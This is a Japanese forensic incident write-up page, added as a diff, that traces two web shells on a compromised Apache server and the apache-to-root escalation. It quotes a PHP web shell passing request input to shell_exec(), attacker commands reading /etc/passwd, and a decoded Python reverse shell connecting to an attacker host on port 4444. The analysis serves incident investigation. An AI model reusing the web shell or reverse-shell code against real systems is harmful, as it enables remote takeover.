@@ -1,0 +1,107 @@
+---
+title: Webシェル
+description: apache権限での任意コード実行
+---
+
+import Evidence from '../../../components/Evidence.astro';
+import Verdict from '../../../components/Verdict.astro';
+
+# Webシェルによるコード実行
+
+<Verdict>
+  <p>
+    root侵害に使われた9月21日のWebシェルと、別の送信元が9月28日に設置したWebシェルを確認した。
+    どちらもHTTPリクエストからOSコマンドを実行できたが、同じファイルや同じ送信元ではない。
+  </p>
+</Verdict>
+
+## root侵害に使われたWebシェル
+
+`192.168.11.204`は2018年9月21日15時12分46秒に`sendmessage.php`へファイルを送信し、その1分15秒後に次のパスへアクセスしていた。
+
+```text
+/var/www/html/webmix3/tmp/7449f92ea0f26445e89ae968227efaabtest.php
+```
+
+このファイルは配布VMDKでは削除済みだった。
+Apacheエラーログには、このファイルの1行目で未指定の`cmd`を`system()`へ渡した記録が残っていた。
+
+<Evidence title="アップロード後の実行記録" source="Apacheアクセスログ / エラーログ" time="2018-09-21 15:12–15:14">
+
+```text
+15:12:46  POST /sendmessage.php                                      200
+15:14:01  GET  /tmp/7449f92ea0f26445e89ae968227efaabtest.php       200
+15:14:01  PHP Warning: system(): Cannot execute a blank command ... on line 1
+```
+
+</Evidence>
+
+同じパスへのPOSTは15時台に繰り返され、21時05分10秒にも記録されている。
+元VMDK上の`/tmp/.a`は、その20秒後の21時05分30秒にapache所有で作成されていた。
+翌22日00時55分01秒のPOST後には、apacheによる`sudo id`と`sudo su -`が成功している。
+このWebシェルへのPOST、`/tmp/.a`の作成、apacheによるsudo、rootセッションの開始が順に記録されていた。
+
+## 9月28日に残されたWebシェル
+
+次のWebシェルは`192.168.11.143`が9月28日に設置した別ファイルで、配布VMDKにも本体が残っていた。
+
+```text
+/var/www/html/webmix3/tmp/5a566099006d3b60892fb091dac8d1bfwebshell.php
+```
+
+| 項目     | 内容                                                               |
+| -------- | ------------------------------------------------------------------ |
+| 所有者   | apache                                                             |
+| 更新日時 | 2018-09-28 15:42                                                   |
+| SHA-256  | `90d349b67d3e95f3e8a76c5565769537ab8232334264f3c027991d69ec09d223` |
+| 記載名   | `Mr.AYUSAM`                                                        |
+
+### コマンド実行機能
+
+WebシェルはHTTPリクエストから受け取った`cmd`を`shell_exec()`へ渡していた。
+入力値の制限も許可リストもない。
+Webシェルへアクセスできれば、任意のOSコマンドを実行できる。
+
+```php title="webshell.php" {5}
+if (!empty($_GET['cmd'])) {
+    $cmd = (string) $_GET['cmd'];
+    // セッションに保存された作業ディレクトリを使用
+    $path = $_SESSION['path'];
+    $output = shell_exec("$cmd $path");
+    showInfo($cmd);
+    echo "<pre>$output</pre>\n";
+}
+```
+
+<Evidence title="Webシェルへ送信されたコマンド" source="Apacheアクセスログ" time="2018-09-28">
+  <p>`ls`、`cd /etc`、`cat /etc/passwd`、`ls /tmp`が順に記録されていた。</p>
+  <p>攻撃者はディレクトリ構成とアカウント情報を調査している。</p>
+
+```text
+15:43:12  cmd=ls
+15:43:32  cmd=cd%20%20/etc
+15:43:44  cmd=cd%20/etc
+15:43:51  cmd=ls
+15:46:14  cmd=cat%20/etc/passwd
+15:46:31  cmd=ls%20/tmp
+```
+
+</Evidence>
+
+### リバースシェル
+
+アクセスログには、Pythonで`192.168.11.143:4444`へ接続するコマンドが複数回残っていた。
+標準入力、標準出力、標準エラーをソケットへ接続し、`/bin/sh -i`を起動するリバースシェルである。
+
+```python title="アクセスログのURLエンコードを復号したコマンド"
+import os, socket, subprocess
+
+s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+s.connect(("192.168.11.143", 4444))
+os.dup2(s.fileno(), 0)
+os.dup2(s.fileno(), 1)
+os.dup2(s.fileno(), 2)
+subprocess.call(["/bin/sh", "-i"])
+```
+
+`172.16.193.213:4444`を接続先とする記録も一度だけ残っている。
